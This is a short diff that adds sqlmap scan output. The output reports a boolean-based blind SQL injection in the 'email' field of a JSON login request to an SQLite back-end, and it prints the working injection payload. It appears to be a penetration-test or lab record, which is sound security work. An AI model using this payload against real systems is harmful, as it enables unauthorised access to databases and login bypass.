@@ -1,0 +1,9 @@
+sqlmap identified the following injection point(s) with a total of 441 HTTP(s) requests:
+---
+Parameter: JSON #1* ((custom) POST)
+    Type: boolean-based blind
+    Title: SQLite AND boolean-based blind - WHERE, HAVING, GROUP BY or HAVING clause (JSON)
+    Payload: {"email": "' AND CASE WHEN 3400=3400 THEN 3400 ELSE JSON(CHAR(118,76,122,110)) END-- OSsw", "password": "x"}
+---
+[19:00:19] [INFO] the back-end DBMS is SQLite
+back-end DBMS: SQLite
